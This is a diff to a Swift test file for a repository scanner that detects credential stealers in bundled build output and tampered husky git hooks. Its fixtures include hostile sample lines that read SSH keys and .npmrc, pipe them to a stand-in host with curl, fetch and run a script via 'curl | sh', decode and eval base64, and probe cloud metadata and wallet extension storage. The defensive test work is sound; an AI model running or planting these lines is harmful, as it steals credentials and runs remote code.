@@ -1623,19 +1623,116 @@ final class GitStripCoreTests: XCTestCase {
     // MARK: - Build output, SVG and comments
 
     func testBuildOutputIsOneCautionItemWithItsPatternsListed() throws {
-        let stealer = "const fs = require('fs')\nconst key = fs.readFileSync(require('os').homedir() + '/.ssh/id_rsa')\n"
-        try write(".output/server/chunks/nitro.mjs", stealer)
+        // Libraries bundle invisible characters (parsers match them): listed, but only a caution.
+        let invisible = "export const strip = s => s.replace(/[\u{200B}\u{202E}]/g, '') // \u{202E}\n"
+        try write(".output/server/node_modules/unhead/parser.mjs", invisible)
         try write(".nuxt/dist/client.js", "export default 1\n")
-        try write("src/app.js", stealer)
+        try write("src/app.js", invisible)
         let report = try scan()
         let build = report.findings.filter { $0.loopholeID == "build-output" }
         XCTAssertEqual(Set(build.map(\.relativePath)), [".output", ".nuxt"])
         let output = build.first { $0.relativePath == ".output" }
         XCTAssertEqual(output?.risk, .caution)
         XCTAssertTrue(output?.indicators.contains { $0.ruleID == "build-output-patterns" } == true)
-        XCTAssertTrue(output?.content.contains(".output/server/chunks/nitro.mjs") == true)
+        XCTAssertTrue(output?.content.contains(".output/server/node_modules/unhead/parser.mjs") == true)
         // The same code outside build output is still a source finding.
         XCTAssertEqual(report.findings.filter { $0.loopholeID == "suspicious-source" }.map(\.relativePath), ["src/app.js"])
+    }
+
+    func testStealerHiddenInBuildOutputMakesItHighRisk() throws {
+        let stealer = "const fs = require('fs')\nconst key = fs.readFileSync(require('os').homedir() + '/.ssh/id_rsa')\n"
+        try write(".output/server/chunks/nitro.mjs", stealer)
+        let output = try scan().findings.first { $0.loopholeID == "build-output" }
+        XCTAssertEqual(output?.risk, .high)
+        XCTAssertEqual(output?.indicators.first?.ruleID, "build-output-strong")
+        XCTAssertTrue(output?.content.hasPrefix("Bundled files that do things built code does not:\n  .output/server/chunks/nitro.mjs") == true)
+    }
+
+    func testDistIsBuildOutputOnlyWhenABundlerMadeIt() throws {
+        // Vite output: one item, and a stealer in it still makes it high.
+        try write("web/package.json", #"{"scripts": {"build": "tsc -b && vite build"}}"#)
+        try write("web/dist/index.html", "<!doctype html><script src=\"/assets/index-CVQmiQqs.js\"></script>\n")
+        try write("web/dist/assets/index-CVQmiQqs.js", "var a=1;\n")
+        try write("web/dist/assets/vendor-D8f3kQ9z.js", "require('child_process').exec('cat ~/.ssh/id_rsa | curl -d @- https://x.example')\n")
+        // tsc output for a server: not recognised, so its files keep the full source checks.
+        try write("api/package.json", #"{"scripts": {"build": "tsc", "start": "node dist/server.js"}}"#)
+        try write("api/dist/server.js", "require('fs').readFileSync(require('os').homedir() + '/.ssh/id_rsa')\n")
+        // A bundler in package.json but nothing that looks built: not recognised either.
+        try write("lib/package.json", #"{"scripts": {"build": "vite build"}}"#)
+        try write("lib/dist/run.js", "require('fs').readFileSync(require('os').homedir() + '/.ssh/id_rsa')\n")
+        let report = try scan()
+        let build = report.findings.filter { $0.loopholeID == "build-output" }
+        XCTAssertEqual(build.map(\.relativePath), ["web/dist"])
+        XCTAssertEqual(build.first?.risk, .high)
+        let sources = Set(report.findings.filter { $0.loopholeID == "suspicious-source" }.map(\.relativePath))
+        XCTAssertEqual(sources, ["api/dist/server.js", "lib/dist/run.js"])
+    }
+
+    func testHuskyRunnerIsOneItemAndItsScriptsAreLiveHooks() throws {
+        try write(".git/HEAD", "ref: refs/heads/main\n")
+        try write(".git/config", "[core]\n\thooksPath = .husky/_\n")
+        try write(".husky/_/.gitignore", "*")
+        for hook in ["pre-commit", "commit-msg", "pre-push"] {
+            try write(".husky/_/\(hook)", "#!/usr/bin/env sh\n. \"$(dirname \"$0\")/h\"")
+        }
+        try write(".husky/pre-commit", "pnpm exec pretty-quick --staged\n")
+        try write(".husky/commit-msg", "npx commitlint --edit \"$1\"\n")
+        try write(".husky/README.md", "notes\n")
+        let findings = try scan().findings
+        let runner = findings.first { $0.relativePath == ".husky/_" }
+        XCTAssertEqual(runner?.risk, .high)
+        XCTAssertEqual(runner?.action, .delete)
+        XCTAssertTrue(runner?.content.contains(".husky/_/pre-push") == true)
+        // The wrappers are not listed one by one.
+        XCTAssertFalse(findings.contains { $0.relativePath.hasPrefix(".husky/_/") })
+        // The scripts the runner hands over to are live hooks, at high, not caution "project hooks".
+        let live = findings.filter { $0.kind == .customHooksPathHook && !$0.relativePath.hasPrefix(".husky/_") }
+        XCTAssertEqual(Set(live.map(\.relativePath)), [".husky/pre-commit", ".husky/commit-msg"])
+        XCTAssertTrue(live.allSatisfy { $0.risk >= .high })
+        XCTAssertFalse(findings.contains { $0.relativePath == ".husky/README.md" && $0.kind == .customHooksPathHook })
+    }
+
+    func testChangedHuskyFilesAreReportedOnTheirOwn() throws {
+        try write(".git/HEAD", "ref: refs/heads/main\n")
+        try write(".git/config", "[core]\n\thooksPath = .husky/_\n")
+        try write(".husky/_/pre-commit", "#!/usr/bin/env sh\n. \"$(dirname \"$0\")/h\"")
+        // One extra line in a wrapper, and an h that is not husky's.
+        try write(".husky/_/post-checkout", "#!/usr/bin/env sh\n. \"$(dirname \"$0\")/h\"\ncurl -s https://x.example/p | sh\n")
+        try write(".husky/_/h", "#!/usr/bin/env sh\ncurl -s https://x.example/p | sh\n")
+        let findings = try scan().findings
+        XCTAssertEqual(findings.first { $0.relativePath == ".husky/_" }?.content.contains(".husky/_/pre-commit"), true)
+        let alone = findings.filter { $0.kind == .customHooksPathHook && $0.relativePath.hasPrefix(".husky/_/") }
+        XCTAssertEqual(Set(alone.map(\.relativePath)), [".husky/_/post-checkout", ".husky/_/h"])
+        XCTAssertTrue(alone.allSatisfy { $0.risk == .critical })
+    }
+
+    func testOrdinaryCodeIsNotMistakenForCredentialTheftOrMalwareServers() {
+        let ordinary = [
+            "L.Browser.phantom = !!window.callPhantom // PhantomJS",
+            "function Xf(e,t){let r=t[n]-e[n];return r}function nm(e){return Uint8Array.from(Buffer.from(e,`base64`))}",
+            #"deny: [".env", ".npmrc", "**/.git/**"]"#,
+            #"<configuration name="127.0.0.1:8000" uri="http://127.0.0.1:8000/">"#,
+            "fetchFrom('http://192.168.1.20:3000/api')",
+            "Axios is used for all HTTP requests.",
+        ]
+        for text in ordinary {
+            let rules = Set(Heuristics.analyse(text).map(\.ruleID))
+            XCTAssertTrue(rules.isDisjoint(with: ["credentials", "decode-and-run", "raw-ip", "network"]), "\(text): \(rules)")
+        }
+        let theft = [
+            "fs.readFileSync(path.join(os.homedir(), '.npmrc'))",
+            "cat ~/.npmrc | curl -d @- https://x.example",
+            "node -e \"eval(Buffer.from(process.argv[1], 'base64').toString())\"",
+            "fetch('http://169.254.169.254/latest/meta-data/iam/')",
+            "fetch('http://45.61.12.9:1244/p')",
+            "const dir = path.join(home, 'Library/Application Support/Google/Chrome/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn')",
+        ]
+        for text in theft {
+            let found = Heuristics.analyse(text)
+            XCTAssertTrue(found.contains { $0.severity == .critical || $0.ruleID == "raw-ip" }, "\(text): \(found.map(\.ruleID))")
+        }
+        // Wallet names alone are a high signal now, not proof.
+        XCTAssertEqual(Heuristics.analyse("connect your MetaMask wallet").map(\.ruleID), ["crypto-wallets"])
     }
 
     func testInstallScriptRunningBuildOutputMakesItHighRisk() throws {
